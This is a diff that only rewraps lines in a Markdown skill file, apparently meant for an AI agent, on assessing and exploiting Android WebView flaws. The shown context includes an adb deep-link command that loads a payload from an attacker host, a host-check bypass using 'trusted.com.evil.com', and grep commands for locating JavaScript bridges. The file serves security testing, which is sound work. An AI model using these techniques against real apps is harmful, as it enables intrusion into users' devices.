@@ -7,7 +7,8 @@ description: Android WebView security assessment and exploitation. Use this skil
 
 Google how to solve the problem before giving up.
 
-A comprehensive guide for assessing and exploiting WebView vulnerabilities in Android applications.
+A comprehensive guide for assessing and exploiting WebView vulnerabilities in
+Android applications.
 
 ## Quick Start
 
@@ -68,7 +69,8 @@ Look for exported activities with VIEW+BROWSABLE intent filters:
 
 - `android:exported="true"` with VIEW intent
 - Custom schemes that route to WebView activities
-- Multiple intent-filter paths (one for external browser, one for internal WebView)
+- Multiple intent-filter paths (one for external browser, one for internal
+  WebView)
 
 ### 1.3 Enumerate JavaScript Interfaces
 
@@ -79,7 +81,8 @@ grep -r "@JavascriptInterface" decompiled/
 grep -r "addJavascriptInterface" decompiled/
 ```
 
-Note the bridge object names (e.g., `javascriptBridge`, `xbridge`, `AndroidInterface`).
+Note the bridge object names (e.g., `javascriptBridge`, `xbridge`,
+`AndroidInterface`).
 
 ## Phase 2: Configuration Analysis
 
@@ -269,7 +272,8 @@ adb shell am start -a android.intent.action.VIEW \
   -d "myscheme://com.example.app/web?url=https://attacker.tld/payload.html"
 ```
 
-**Detection:** If your payload executes JavaScript, the app likely has an order-of-checks bug.
+**Detection:** If your payload executes JavaScript, the app likely has an
+order-of-checks bug.
 
 ### 3.5 Host Check Bypass
 
@@ -284,7 +288,8 @@ if (!host.endsWith(".trusted.com")) {
 }
 ```
 
-**Exploit:** Use hosts like `trusted.com.evil.com` or `com.trusted.com` that satisfy the second clause.
+**Exploit:** Use hosts like `trusted.com.evil.com` or `com.trusted.com` that
+satisfy the second clause.
 
 ## Phase 4: Advanced Techniques
 
@@ -377,7 +382,10 @@ For developers reviewing findings:
 
 ## References
 
-- [Android WebView Security](https://developer.android.com/guide/webapps/security)
-- [HackTricks WebView Attacks](https://book.hacktricks.xyz/pentesting-mobile/android-pentesting/webview-attacks)
-- [Pwn2Own 2024 Samsung S24](https://maliciouserection.com/2025/05/13/pwn2own-ireland-2024-samsung-s24-attack-chain-whitepaper.html)
+- [Android WebView
+  Security](https://developer.android.com/guide/webapps/security)
+- [HackTricks WebView
+  Attacks](https://book.hacktricks.xyz/pentesting-mobile/android-pentesting/webview-attacks)
+- [Pwn2Own 2024 Samsung
+  S24](https://maliciouserection.com/2025/05/13/pwn2own-ireland-2024-samsung-s24-attack-chain-whitepaper.html)
 - [Intent Injection](intent-injection.md)
